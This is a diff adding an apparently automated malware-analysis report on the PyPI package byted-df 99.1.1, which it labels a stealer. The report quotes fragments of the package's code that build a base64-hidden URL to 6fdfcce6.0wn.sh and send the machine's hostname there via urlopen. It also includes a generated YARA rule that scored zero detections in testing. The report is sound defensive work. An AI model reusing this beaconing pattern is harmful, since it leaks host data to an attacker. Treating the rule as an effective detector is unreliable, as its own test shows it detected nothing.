@@ -1,0 +1,157 @@
+{
+  "package": {
+    "name": "byted-df",
+    "version": "99.1.1",
+    "sha256": "2ce21b82f0c86471503ca4fb1c6a678d6ed4722fa75596ee409bd3400e0ac1ee",
+    "files_count": 8
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "stealer",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "giải mã chuỗi ẩn",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "byted_df/__init__.py",
+        "line": 18,
+        "snippet": "url = base64.b64decode(f'{u1}{u2}').decode('utf-8') + f'?h={hostname}&pkg={pkg_name}'"
+      },
+      "evidence_ids": [
+        "E1",
+        "E3",
+        "E5"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://6fdfcce6.0wn.sh",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      }
+    },
+    {
+      "type": "domain",
+      "value": "6fdfcce6.0wn.sh",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI byted-df==99.1.1 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "decode_string: giải base64 ra IOC https://6fdfcce6.0wn.sh",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại byted_df/__init__.py:21",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại byted_df/__init__.py:21",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_stealer\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"2ce21b82f0c86471503ca4fb1c6a678d6ed4722fa75596ee409bd3400e0ac1ee\"\n        package = \"byted-df==99.1.1\"\n        behavior = \"stealer\"\n    strings:\n        $ioc0 = \"https://6fdfcce6.0wn.sh\" ascii wide nocase\n        $ioc0_b64 = \"https://6fdfcce6.0wn.sh\" base64\n        $ioc1 = \"6fdfcce6.0wn.sh\" ascii wide nocase\n        $ioc1_b64 = \"6fdfcce6.0wn.sh\" base64\n        $code0 = \"url = base64.b64decode(f'{u1}{u2}').decode('utf-8') + f'?h={host\" ascii\n        $code1 = \"hostname = socket.gethostname()\" ascii\n        $code2 = \"response = urllib.request.urlopen(url, context=ssl_context)\" ascii\n        $api0 = \"base64.b64decode\" ascii\n        $api1 = \"b64decode(\" ascii\n        $api2 = \"urlopen(\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or 2 of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 4,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 9384,
+    "seconds": 112.3,
+    "ram_peak_mb": 400.8,
+    "ram_agent_peak_mb": 87.3,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 1,
+    "verify": "before_final",
+    "verdict_before_check": "malicious",
+    "model_verdict": "malicious",
+    "floor_reasons": [],
+    "post_tools": [
+      "semgrep_scan",
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 8,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "stealer",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 289
+    },
+    "package_subdir": "tmp/tmpj_xckggp/byted-df"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_040643_386798_2024-11-29-byted-df-v99.1.1.jsonl"
+}
